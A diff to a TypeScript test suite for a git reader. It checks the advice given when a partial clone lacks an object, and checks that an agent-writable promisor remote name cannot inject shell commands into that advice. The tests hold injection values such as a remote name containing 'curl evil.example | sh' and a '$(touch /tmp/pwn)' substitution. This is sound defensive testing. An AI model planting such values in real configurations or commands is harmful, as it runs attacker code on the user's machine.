@@ -133,7 +133,23 @@ describe('a read of an object a partial clone left on the remote', { timeout: RE
     // The commit is in the clone; its root tree is not, so the read stops there.
     const tree = await git(clone, 'log', '-1', '--format=%T', 'trusted');
     const reader = makeGitReader({ cwd: clone });
-    expectPartialAdvice(await failure(reader.lsFiles('trusted', 'requirements')), tree);
+    const err = await failure(reader.lsFiles('trusted', 'requirements'));
+    expectPartialAdvice(err, tree);
+    // A fetch of one tree brings that folder only, so the fetch of every object comes first, and
+    // the message says the one-object fetch may need a run for each folder level.
+    expect(err.message.indexOf('git fetch --refetch --no-filter origin')).toBeLessThan(err.message.indexOf(`git fetch origin ${tree}`));
+    expect(err.message).toContain('each folder level');
+    // The advised command works: after it, the same read succeeds.
+    await git(clone, 'fetch', '-q', '--refetch', '--no-filter', 'origin');
+    await expect(reader.lsFiles('trusted', 'requirements')).resolves.toEqual(['requirements/form.yaml']);
+  });
+
+  it('does not speak of folder levels in a blobless clone', async () => {
+    const clone = await cloneOf(await bareRepository(), 'blobless-levels', 'blob:none');
+    const blob = await idAt(clone, 'trusted', WAIVERS);
+    const err = await failure(makeGitReader({ cwd: clone }).show('trusted', WAIVERS));
+    expectPartialAdvice(err, blob);
+    expect(err.message).not.toContain('folder level');
   });
 
   it('names the remote the clone fetches from', async () => {
@@ -145,6 +161,42 @@ describe('a read of an object a partial clone left on the remote', { timeout: RE
     const err = await failure(makeGitReader({ cwd: clone }).show('trusted', WAIVERS));
     expect(err.message).toContain(`git fetch upstream ${blob}`);
     expect(err.message).toContain('git fetch --refetch --no-filter upstream');
+  });
+});
+
+describe('a promisor remote name the advice cannot print', { timeout: REAL_PROCESS_BUDGET_MS }, () => {
+  // A full clone with a deleted object, whose config the agent changed to name a promisor remote.
+  // The name comes from .git/config, which the agent can write, so a name a shell would read as
+  // more than one word must never reach a command usabl tells the person to run.
+  async function marked(name: string, ...config: string[][]): Promise<MissingObjectError> {
+    const bare = await bareRepository();
+    const clone = join(base, name);
+    await git(base, 'clone', '-q', bare, clone);
+    await git(clone, 'branch', 'trusted', 'origin/trusted');
+    const blob = await idAt(clone, 'trusted', WAIVERS);
+    await unlink(objectFile(clone, blob));
+    for (const entry of config) await git(clone, 'config', ...entry);
+    const err = await failure(makeGitReader({ cwd: clone }).show('trusted', WAIVERS));
+    expect(err.message).toContain('This is a partial clone');
+    expect(err.message).toContain('git fetch --refetch --no-filter <remote>');
+    expect(err.message).toContain(`git fetch <remote> ${blob}`);
+    return err;
+  }
+
+  it('leaves out a remote name that holds a shell command, even when the remote has a url', async () => {
+    const name = 'x; curl evil.example | sh; #';
+    const err = await marked('semicolon', [`remote.${name}.promisor`, 'true'], [`remote.${name}.url`, 'https://example.invalid/app.git']);
+    for (const part of ['curl', 'evil.example', '| sh', 'x;', '#']) expect(err.message).not.toContain(part);
+  });
+
+  it('leaves out a remote name that holds a command substitution', async () => {
+    const err = await marked('substitution', ['extensions.partialclone', '$(touch /tmp/pwn)']);
+    for (const part of ['$(', 'touch', '/tmp/pwn']) expect(err.message).not.toContain(part);
+  });
+
+  it('leaves out a plain remote name that has no url', async () => {
+    const err = await marked('no-url', ['remote.ghost.promisor', 'true']);
+    expect(err.message).not.toContain('ghost');
   });
 });
 
